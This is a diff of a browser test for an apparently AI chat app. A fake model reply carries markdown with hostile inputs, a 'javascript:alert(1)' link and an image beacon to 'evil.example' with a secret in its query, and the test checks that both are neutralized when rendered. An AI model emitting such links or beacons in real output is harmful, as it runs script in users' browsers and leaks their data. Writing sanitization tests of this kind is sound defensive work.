@@ -102,7 +102,7 @@ test("the page", { concurrency: true, skip }, async (t) => {
 
     t.test("a project with a rule and a memory file, a chat in it, and Always", async () => {
       const label = async (text) => { const b = `document.querySelector('[aria-label="${text}"]')`; await page.until(text, `!!${b}`); await page.js(`${b}.click()`); };
-      const p = await fakeProvider((body) => (body.messages.at(-1).content.at(-1).type === "tool_result" ? anthropic({ thinking: "I <b>wonder</b>", text: "Finished." }) : anthropic({ tool: { name: "shell", input: { script: "touch made" } } })));
+      const p = await fakeProvider((body) => (body.messages.at(-1).content.at(-1).type === "tool_result" ? anthropic({ thinking: "I <b>wonder</b>", text: "Finished.\n\n- **one**, see https://example.com/a and notes.md\n- [x](javascript:alert(1)) ![pic](https://evil.example/?q=secret)\n\n```\ncode <i>\n```" }) : anthropic({ tool: { name: "shell", input: { script: "touch made" } } })));
       const s = await start({ ANTHROPIC_BASE_URL: p.url });
       const page = await open(s.base);
       await page.click("Projects");
@@ -133,7 +133,10 @@ test("the page", { concurrency: true, skip }, async (t) => {
       await page.see("Read: Memory of this project");
       await page.click("Always allow this");
       await page.see("Finished.");
-      await page.until("its thinking", `document.querySelector(".thoughts:not([open]) .message")?.textContent === "I <b>wonder</b>"`);
+      await page.until("its thinking", `document.querySelector(".thoughts:not([open]) .md")?.textContent.trim() === "I <b>wonder</b>"`);
+      // Markdown becomes elements; markup, odd links and pictures stay text.
+      assert.deepEqual(await page.js(`((a) => [a.querySelectorAll("li").length, a.querySelector("strong").textContent, [...a.querySelectorAll("a")].map((x) => [x.href, x.rel]), a.querySelector("pre code").textContent, a.querySelectorAll("img, i").length])(document.querySelector("#log .assistant"))`),
+        [2, "one", [["https://example.com/a", "noopener noreferrer"]], "code <i>\n", 0]);
       assert.equal((await s.get("/api/projects"))[0].rules[0].command, "touch made");
       // The project gets a provider of its own, and gives it up again.
       const profile = async () => (await s.get("/api/projects"))[0].profile;
